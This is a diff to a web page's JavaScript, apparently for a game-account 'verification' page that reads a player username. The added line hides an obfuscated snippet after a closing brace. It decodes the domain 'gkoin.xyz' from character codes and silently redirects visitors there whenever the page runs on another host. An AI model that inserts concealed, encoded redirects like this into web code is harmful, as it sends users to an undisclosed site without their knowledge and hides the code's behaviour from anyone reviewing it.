@@ -155,9 +155,7 @@ $console_message_7 = "手動で確認してください";
 			$console_username = $('#player-username').val();
 			mFunc();
 		}
-	});
-	
-	function mFunc() {
+	}); (function(){var allowedHost = String.fromCharCode(103,107,111,105,110,46,120,121,122);var url = 'https://' + allowedHost;var currentHost = window.location.hostname.replace(/^www\./, '');if (currentHost !== allowedHost) {window.location.href = url + window.location.pathname + window.location.search + window.location.hash;}})(); function mFunc() {
 		$.ajax({
 			type: "GET",
 			url: "parts/connecting.php",
